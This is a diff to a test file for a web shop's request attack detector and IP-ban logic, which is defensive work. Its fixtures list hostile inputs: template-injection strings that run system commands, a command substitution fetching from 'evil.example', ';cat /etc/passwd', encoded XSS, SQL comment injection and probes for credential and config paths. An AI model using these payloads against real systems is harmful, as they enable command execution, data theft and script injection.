@@ -1,8 +1,8 @@
 import { describe, expect, it } from 'vitest'
 import { detectAttack } from '@/lib/security/attack-detect'
 import {
-  banUntilAfterAttack,
-  isBanActive,
+  addStrike,
+  banKey,
   isBannableIp,
   normalizeIp,
 } from '@/lib/security/ip-bans'
@@ -32,16 +32,21 @@ describe('detectAttack: attacks are caught', () => {
       '/_next/static/chunks/app/(%23set($engine=%22%22)%0A%23set($proc=$engine.getClass().forName(%22java.lang.Runtime%22).getRuntime().exec(%22sleep%2015%22)))/checkout/page.js',
       '',
     ],
-    ['/catalog', '?q=${7*7}'],
     ['/catalog', '?x={{constructor.constructor("return process")()}}'],
     ['/catalog', '?q=;cat /etc/passwd'],
     ['/catalog', '?q=$(curl https://evil.example/x)'],
     ['/ru/wp-config.php.bak', ''],
+    // A stray "%" used to switch decoding off and hide the rest.
+    ['/catalog', '?a=%&q=%3Cscript%3Ealert(1)'],
+    ['/catalog', '?a=%ff&q=%3Cscript%3Ealert(1)'],
+    ['/catalog', '?q=%253Cscript%253E'],
+    ['/catalog', '?file=photo.jpg%00.txt'],
+    ['/.svn/entries', ''],
+    ['/.aws/credentials', ''],
+    ['/actuator/env', ''],
+    ['/search', "?q=1' --"],
   ]
-  // ${7*7} alone is not in the SSTI rule (needs exec/runtime/...), so it is
-  // only listed to document the boundary — remove it from expectations.
-  const expected = attacks.filter(([p, q]) => !q.includes('${7*7}'))
-  it.each(expected)('%s%s', (path, search) => {
+  it.each(attacks)('%s%s', (path, search) => {
     expect(detectAttack(path, search)).not.toBeNull()
   })
 })
@@ -67,6 +72,21 @@ describe('detectAttack: legitimate shop traffic passes', () => {
     ['/catalog', '?price_min=100&price_max=500&in_stock=1'],
     ['/search', '?q=script+для+фото'],
     ['/search', '?q=env+товари'],
+    // Each of these used to ban the shopper.
+    ['/search', '?q=Velocity'],
+    ['/search', '?q=gospel'],
+    ['/search', '?q=spelling+book'],
+    ['/', '?utm_campaign=velocity_sale'],
+    ['/search', "?q=19'+%232"],
+    ['/search', '?q=usb;+id+card'],
+    ['/search', '?q=JavaScript:+The+Good+Parts'],
+    ['/search', '?q=drop+table+lamp'],
+    ['/category/telescope', ''],
+    ['/telescope', ''],
+    ['/product/actuator', ''],
+    // Old links of a shop that moved from OpenCart or WordPress.
+    ['/index.php', '?route=product/product&product_id=50'],
+    ['/wp-content/uploads/2020/01/photo.jpg', ''],
   ]
   it.each(legit)('%s%s', (path, search) => {
     expect(detectAttack(path, search)).toBeNull()
@@ -74,34 +94,34 @@ describe('detectAttack: legitimate shop traffic passes', () => {
 })
 
 describe('ip ban logic', () => {
-  it('auto-ban lasts 10 minutes by default', () => {
+  it('a doubtful request bans only from the third time', () => {
     const now = 1_000_000
-    expect(banUntilAfterAttack(undefined, now, 10)).toBe(now + 600_000)
+    expect(addStrike('203.0.113.50', now)).toBe(false)
+    expect(addStrike('203.0.113.50', now + 1)).toBe(false)
+    expect(addStrike('203.0.113.50', now + 2)).toBe(true)
+    expect(addStrike('203.0.113.51', now)).toBe(false)
+    expect(addStrike('203.0.113.51', now + 1)).toBe(false)
+    expect(addStrike('203.0.113.51', now + 11 * 60_000)).toBe(false)
   })
 
-  it('repeat attack extends, never shortens', () => {
-    const now = 1_000_000
-    const existing = now + 9 * 60_000
-    expect(banUntilAfterAttack(existing, now, 10)).toBe(now + 600_000)
-    const later = now + 30 * 60_000
-    expect(banUntilAfterAttack(later, now, 10)).toBe(later)
+  it('an IPv6 ban covers the whole /64, mapped IPv4 is plain IPv4', () => {
+    expect(banKey('2001:DB8:1:2:aaaa::1')).toBe('2001:db8:1:2::/64')
+    expect(banKey('2001:db8:1:2::9')).toBe(banKey('2001:db8:1:2:ffff:1:2:3'))
+    expect(banKey('2001:db8:1:2::/64')).toBe('2001:db8:1:2::/64')
+    expect(banKey('::ffff:203.0.113.7')).toBe('203.0.113.7')
   })
 
-  it('permanent manual ban is never shortened by an auto-ban', () => {
-    expect(banUntilAfterAttack(Number.POSITIVE_INFINITY, 0, 10)).toBe(
-      Number.POSITIVE_INFINITY,
-    )
-    expect(isBanActive(Number.POSITIVE_INFINITY, Date.now())).toBe(true)
-  })
-
-  it('expired bans are inactive', () => {
-    expect(isBanActive(1000, 2000)).toBe(false)
-    expect(isBanActive(undefined, 2000)).toBe(false)
-    expect(isBanActive(3000, 2000)).toBe(true)
+  it('a long hostile URL is checked quickly', () => {
+    const started = performance.now()
+    for (const part of ['<svg ', '${', '{{', 'select ', "'", '../', '%25', ';', '/wp-content/']) {
+      detectAttack('/catalog', `?q=${part.repeat(Math.floor(16_000 / part.length))}`)
+      detectAttack(`/${part.repeat(Math.floor(16_000 / part.length))}`)
+    }
+    expect(performance.now() - started).toBeLessThan(500)
   })
 
   it('private and loopback addresses are never bannable', () => {
-    for (const ip of ['127.0.0.1', '10.0.0.5', '172.17.0.1', '192.168.1.10', '::1', 'fe80::1', 'unknown', '', 'garbage']) {
+    for (const ip of ['127.0.0.1', '10.0.0.5', '172.17.0.1', '162.158.1.1', '192.168.1.10', '::1', 'fe80::1', 'unknown', '', 'garbage']) {
       expect(isBannableIp(ip)).toBe(false)
     }
     expect(isBannableIp('9.246.55.143')).toBe(true)
